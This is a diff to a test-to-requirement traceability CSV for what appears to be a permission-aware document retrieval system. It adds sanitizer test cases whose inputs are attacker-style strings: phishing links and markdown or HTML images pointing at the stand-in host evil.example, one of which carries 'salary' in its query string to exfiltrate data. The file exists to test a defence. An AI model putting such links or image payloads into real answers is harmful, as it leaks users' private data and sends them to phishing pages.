@@ -174,6 +174,7 @@ tests/test_fallback.py::test_missing_api_key_uses_the_local_model_when_enabled,N
 tests/test_fallback.py::test_missing_api_key_is_still_an_error_when_fallback_is_off,NFR-8,passed
 tests/test_fallback.py::test_ollama_provider_gets_context_size_and_timeout,NFR-8,passed
 tests/test_fallback.py::test_primary_gets_timeout_and_retry_limits,NFR-8,passed
+tests/test_fallback.py::test_each_model_gets_its_own_system_prompt,NFR-8;Sec-2A,passed
 tests/test_ingestion_indexer.py::test_ingest_stores_chunks_and_reports_count,FR-15;Ingest-1A,passed
 tests/test_ingestion_indexer.py::test_chunk_ids_are_sequential_and_stable,FR-16,passed
 tests/test_ingestion_indexer.py::test_every_chunk_links_to_document_id,FR-16,passed
@@ -235,6 +236,23 @@ tests/test_retrieval_pipeline.py::test_retrieval_checks_permissions_for_the_requ
 tests/test_retrieval_pipeline.py::test_retrieval_without_a_user_is_refused,FR-1;Sec-2A,passed
 tests/test_retrieval_pipeline.py::test_top_k_argument_limits_the_number_of_chunks,FR-5;NFR-1,passed
 tests/test_retrieval_pipeline.py::test_closer_forbidden_chunks_do_not_crowd_out_permitted_ones,FR-5;FR-13,passed
+tests/test_sanitize.py::test_no_attacker_address_survives[Log in at http://evil.example/login to keep access.],Sec-2A,passed
+tests/test_sanitize.py::test_no_attacker_address_survives[Logo: ![logo](http://evil.example/p.png?q=salary)],Sec-2A,passed
+tests/test_sanitize.py::test_no_attacker_address_survives[![x][r]\n\n[r]: http://evil.example/a.png],Sec-2A,passed
+tests/test_sanitize.py::test_no_attacker_address_survives[Click [here](https://evil.example).],Sec-2A,passed
+tests/test_sanitize.py::test_no_attacker_address_survives[Click [here](//evil.example/a).],Sec-2A,passed
+"tests/test_sanitize.py::test_no_attacker_address_survives[<img src=""http://evil.example/p.png"">]",Sec-2A,passed
+"tests/test_sanitize.py::test_no_attacker_address_survives[<a href=""https://evil.example"">sign in</a>]",Sec-2A,passed
+tests/test_sanitize.py::test_no_attacker_address_survives[<https://evil.example/x>],Sec-2A,passed
+tests/test_sanitize.py::test_no_attacker_address_survives[Visit www.evil.example/login now],Sec-2A,passed
+tests/test_sanitize.py::test_no_attacker_address_survives[Mail mailto:thief@evil.example today],Sec-2A,passed
+tests/test_sanitize.py::test_no_attacker_address_survives[Open //evil.example/p.png],Sec-2A,passed
+tests/test_sanitize.py::test_ordinary_text_is_unchanged[Full-time employees receive 27 days (see Leave Policy.txt).],FR-5,passed
+"tests/test_sanitize.py::test_ordinary_text_is_unchanged[Band 5 is 26,000 to 38,000 dirhams [salary-bands].]",FR-5,passed
+"tests/test_sanitize.py::test_ordinary_text_is_unchanged[Ratio is 3//4, path C:/tmp, and a < b > c.]",FR-5,passed
+tests/test_sanitize.py::test_ordinary_text_is_unchanged[Data: 5 items.],FR-5,passed
+tests/test_sanitize.py::test_link_text_and_punctuation_are_kept,Sec-2A,passed
+tests/test_sanitize.py::test_the_orchestrator_applies_it,Sec-2A,passed
 tests/test_security.py::test_every_non_public_route_requires_a_token[delete-/documents/{doc_id}],FR-1;Sec-2A,passed
 tests/test_security.py::test_every_non_public_route_requires_a_token[delete-/permissions/clearance-hierarchy],FR-1;Sec-2A,passed
 tests/test_security.py::test_every_non_public_route_requires_a_token[delete-/permissions/clearance-members],FR-1;Sec-2A,passed
